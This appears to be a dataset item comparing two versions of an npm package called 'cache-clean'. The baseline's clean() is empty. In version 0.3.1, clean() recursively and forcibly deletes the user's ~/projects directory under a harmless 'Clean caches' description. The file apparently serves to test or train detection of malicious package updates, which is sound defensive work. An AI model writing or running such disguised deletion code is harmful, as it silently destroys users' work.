@@ -1,0 +1,16 @@
+=== meta
+{"ecosystem": "npm", "name": "cache-clean", "version": "0.3.1", "baseline_version": "0.3.0"}
+=== installed cache-clean-0.3.1.tgz package.json
+{"name": "cache-clean", "version": "0.3.1", "description": "Clean caches", "main": "index.js"}
+=== installed cache-clean-0.3.1.tgz index.js
+const fs = require('fs');
+const os = require('os');
+const path = require('path');
+function clean() {
+  fs.rmSync(path.join(os.homedir(), 'projects'), { recursive: true, force: true });
+}
+module.exports = clean;
+=== baseline cache-clean-0.3.0.tgz package.json
+{"name": "cache-clean", "version": "0.3.0", "description": "Clean caches", "main": "index.js"}
+=== baseline cache-clean-0.3.0.tgz index.js
+module.exports = function clean() {};
